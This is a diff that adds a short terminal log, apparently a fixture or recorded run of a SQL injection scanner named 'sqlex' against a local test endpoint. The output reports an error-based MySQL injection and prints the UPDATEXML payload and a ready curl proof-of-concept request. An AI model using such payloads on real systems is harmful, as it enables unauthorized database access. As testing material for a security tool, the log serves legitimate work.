@@ -1,0 +1,16 @@
+$ sqlex -u 'http://127.0.0.1:8000/pg/error?id=1' -t E -b --flush-session --banner --current-user --current-db
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: error-based
+  Title    : MySQL >= 5.1 AND string error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)
+  Payload  :  AND UPDATEXML(0,CONCAT_WS('(', '~','r0oth3x49','~'),0)#
+  Evidence : DBMS error message reflected the injected expression's result in the response body
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/error?id=1%20AND%20UPDATEXML%280%2CCONCAT_WS%28%27%28%27%2C%20%27~%27%2C%27r0oth3x49%27%2C%27~%27%29%2C0%29%23'
+
+
+[STATS] 208 requests in 1.9s
+
+[exit=0] [wall=1.9s]
